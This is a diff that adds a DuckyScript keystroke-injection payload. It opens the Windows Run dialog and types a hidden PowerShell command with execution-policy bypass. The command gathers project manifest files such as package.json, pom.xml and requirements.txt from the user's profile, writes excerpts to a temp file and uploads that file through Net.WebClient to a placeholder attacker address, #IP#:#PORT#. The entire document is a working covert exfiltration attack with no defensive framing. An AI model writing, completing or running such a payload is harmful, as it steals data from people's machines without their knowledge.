@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Get-ChildItem $env:USERPROFILE -Recurse -Depth 4
+STRING  -Force -Include package.json,pom.xml,build.gradle,requirements.txt,*.csproj -EA 0|Select
+STRING  -First 40|%{'### '+$_.FullName;Get-Content $_.FullName -TotalCount 20}|Out-File
+STRING  $env:TEMP\mn.txt -Encoding utf8;$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\mn.txt')|Out-Null"
+ENTER
